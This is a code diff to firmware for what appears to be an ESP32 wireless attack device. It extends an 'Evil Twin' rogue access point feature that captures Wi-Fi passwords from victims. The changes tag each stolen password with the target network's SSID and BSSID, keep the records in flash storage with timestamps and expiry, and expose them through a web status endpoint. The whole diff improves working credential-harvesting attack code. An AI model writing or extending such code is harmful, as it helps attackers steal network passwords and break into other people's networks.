@@ -62,7 +62,7 @@ static char s_sta_ip[16] = "0.0.0.0";
 
 /* ================= Evil Twin (verified) state ================= */
 #define ET_MAX_CAPTURED 8
-typedef struct { char pass[65]; int64_t t; } et_cap_t;
+typedef struct { char pass[65]; char ssid[33]; char bssid[18]; int64_t t; } et_cap_t;
 static volatile bool s_et_active = false;
 static char s_et_ssid[33];
 static uint8_t s_et_bssid[6];
@@ -95,10 +95,13 @@ static void et_caps_save(void) {
     nvs_handle_t h;
     if (nvs_open(NVS_NS, NVS_READWRITE, &h) != ESP_OK) return;
     /* store as text blob: "pass=epoch|pass=epoch|..." */
-    char buf[512]; size_t pos = 0;
-    for (int i = 0; i < s_et_cap_count && pos < sizeof(buf) - 80; i++) {
-        pos += snprintf(buf + pos, sizeof(buf) - pos, "%s=%lld|",
-                        s_et_caps[i].pass, (long long)(s_et_caps[i].t / 1000000));
+    char buf[768]; size_t pos = 0;
+    int64_t epoch_now = s_et_boot_epoch > 0 ? s_et_boot_epoch : (esp_timer_get_time() / 1000000);
+    for (int i = 0; i < s_et_cap_count && pos < sizeof(buf) - 130; i++) {
+        int64_t age_s = (esp_timer_get_time() - s_et_caps[i].t) / 1000000;
+        int64_t stamp = epoch_now - age_s;
+        pos += snprintf(buf + pos, sizeof(buf) - pos, "%s@%s@%s=%lld|",
+                        s_et_caps[i].ssid, s_et_caps[i].bssid, s_et_caps[i].pass, (long long)stamp);
     }
     if (pos > 0) buf[pos - 1] = 0;
     nvs_set_str(h, ET_NVS_KEY, buf);
@@ -109,30 +112,49 @@ static void et_caps_save(void) {
 static void et_caps_load(void) {
     nvs_handle_t h;
     if (nvs_open(NVS_NS, NVS_READONLY, &h) != ESP_OK) return;
-    char buf[512];
+    char buf[768];
     size_t len = sizeof(buf);
     if (nvs_get_str(h, ET_NVS_KEY, buf, &len) == ESP_OK && len > 1) {
         int64_t now_us = esp_timer_get_time();
         int64_t now_boot_s = now_us / 1000000;
+        int64_t now_wall = s_et_boot_epoch > 0 ? s_et_boot_epoch : 0;
         s_et_cap_count = 0;
         char *save = NULL;
         char *tok = strtok_r(buf, "|", &save);
         while (tok && s_et_cap_count < ET_MAX_CAPTURED) {
-            char *eq = strchr(tok, '=');
+            /* format: ssid@bssid@pass=epoch  (purana: pass=epoch) */
+            char *eq = strrchr(tok, '=');
             if (eq) {
                 *eq = 0;
                 long long stamp = atoll(eq + 1);
-                /* expire: agar boot epoch sync ho to wall-clock se, warna boot+age se */
-                int64_t age_s = (s_et_boot_epoch > 0)
-                    ? (s_et_boot_epoch - stamp)
-                    : (now_boot_s - (int64_t)(stamp % 100000000)); /* rough fallback */
-                if (s_et_boot_epoch > 0 && (stamp < s_et_boot_epoch - ET_CAP_KEEP_S)) {
-                    /* purana: skip */
+                char *ss = tok, *bs = NULL, *pw = tok;
+                char *a1 = strchr(tok, '@');
+                if (a1) {
+                    *a1 = 0; ss = tok;
+                    char *a2 = strchr(a1 + 1, '@');
+                    if (a2) { *a2 = 0; bs = a1 + 1; pw = a2 + 1; }
+                    else { pw = a1 + 1; bs = ""; }
+                } else { ss = ""; bs = ""; pw = tok; }
+                int64_t age_s;
+                if (now_wall > 0) {
+                    age_s = now_wall - (int64_t)stamp;
+                    if (age_s < 0) age_s = 0;
+                    if (age_s > ET_CAP_KEEP_S) { tok = strtok_r(NULL, "|", &save); continue; }
                 } else {
-                    snprintf(s_et_caps[s_et_cap_count].pass, sizeof(s_et_caps[s_et_cap_count].pass), "%.64s", tok);
-                    s_et_caps[s_et_cap_count].t = now_us - (age_s > 0 ? age_s * 1000000 : 0);
-                    s_et_cap_count++;
+                    /* clock sync nahi: stamp (seconds) boot ke waqt save hua tha;
+                       boot ke baad elapsed time se age nikalo (agar stamp > boot uptime to purana boot) */
+                    if ((int64_t)stamp <= now_boot_s + 60) {
+                        age_s = now_boot_s - (int64_t)stamp;
+                        if (age_s > ET_CAP_KEEP_S) { tok = strtok_r(NULL, "|", &save); continue; }
+                    } else {
+                        age_s = 0;   /* pichhle boot ka stamp: abhi valid maano */
+                    }
                 }
+                snprintf(s_et_caps[s_et_cap_count].ssid, sizeof(s_et_caps[s_et_cap_count].ssid), "%.32s", ss);
+                snprintf(s_et_caps[s_et_cap_count].bssid, sizeof(s_et_caps[s_et_cap_count].bssid), "%.17s", bs);
+                snprintf(s_et_caps[s_et_cap_count].pass, sizeof(s_et_caps[s_et_cap_count].pass), "%.64s", pw);
+                s_et_caps[s_et_cap_count].t = now_us - (age_s > 0 ? age_s * 1000000 : 0);
+                s_et_cap_count++;
             }
             tok = strtok_r(NULL, "|", &save);
         }
@@ -1811,7 +1833,8 @@ static void wifi_event_handler(void *arg, esp_event_base_t base, int32_t id, voi
 
         if (!s_time_synced) {
             s_time_synced = true;
-            s_et_boot_epoch = (int64_t)time(NULL); /* only ever try once per boot */
+            s_et_boot_epoch = (int64_t)time(NULL);
+            et_caps_load();   /* re-load with wall clock: expire + age fix */ /* only ever try once per boot */
             esp_sntp_setoperatingmode(ESP_SNTP_OPMODE_POLL);
             esp_sntp_setservername(0, "pool.ntp.org");
             esp_sntp_init();
@@ -4147,19 +4170,27 @@ static esp_err_t cyber_beacon_status_handler(httpd_req_t *req) {
 /* ================= Evil Twin (verified) functions ================= */
 static void et_add_captured(const char *pass) {
     if (!pass || !pass[0]) return;
+    char bs[18];
+    snprintf(bs, sizeof(bs), "%02X:%02X:%02X:%02X:%02X:%02X",
+             s_et_bssid[0], s_et_bssid[1], s_et_bssid[2], s_et_bssid[3], s_et_bssid[4], s_et_bssid[5]);
     for (int i = 0; i < s_et_cap_count; i++) {
-        if (strcmp(s_et_caps[i].pass, pass) == 0) { s_et_caps[i].t = esp_timer_get_time(); return; }
+        if (strcmp(s_et_caps[i].pass, pass) == 0 && strcmp(s_et_caps[i].ssid, s_et_ssid) == 0) {
+            s_et_caps[i].t = esp_timer_get_time();
+            et_caps_save();
+            return;
+        }
     }
+    int slot = s_et_cap_count;
     if (s_et_cap_count < ET_MAX_CAPTURED) {
-        snprintf(s_et_caps[s_et_cap_count].pass, sizeof(s_et_caps[s_et_cap_count].pass), "%.64s", pass);
-        s_et_caps[s_et_cap_count].t = esp_timer_get_time();
         s_et_cap_count++;
     } else {
-        int oldest = 0;
-        for (int i = 1; i < s_et_cap_count; i++) if (s_et_caps[i].t < s_et_caps[oldest].t) oldest = i;
-        snprintf(s_et_caps[oldest].pass, sizeof(s_et_caps[oldest].pass), "%.64s", pass);
-        s_et_caps[oldest].t = esp_timer_get_time();
+        slot = 0;
+        for (int i = 1; i < s_et_cap_count; i++) if (s_et_caps[i].t < s_et_caps[slot].t) slot = i;
     }
+    snprintf(s_et_caps[slot].pass, sizeof(s_et_caps[slot].pass), "%.64s", pass);
+    snprintf(s_et_caps[slot].ssid, sizeof(s_et_caps[slot].ssid), "%.32s", s_et_ssid);
+    snprintf(s_et_caps[slot].bssid, sizeof(s_et_caps[slot].bssid), "%.17s", bs);
+    s_et_caps[slot].t = esp_timer_get_time();
     et_caps_save();
 }
 
@@ -4487,6 +4518,8 @@ static esp_err_t cyber_et_status_handler(httpd_req_t *req) {
     for (int i = 0; i < s_et_cap_count; i++) {
         cJSON *o = cJSON_CreateObject();
         cJSON_AddStringToObject(o, "pass", s_et_caps[i].pass);
+        cJSON_AddStringToObject(o, "ssid", s_et_caps[i].ssid);
+        cJSON_AddStringToObject(o, "bssid", s_et_caps[i].bssid);
         cJSON_AddNumberToObject(o, "ago_s", (int)((esp_timer_get_time() - s_et_caps[i].t) / 1000000));
         cJSON_AddItemToArray(caps, o);
     }
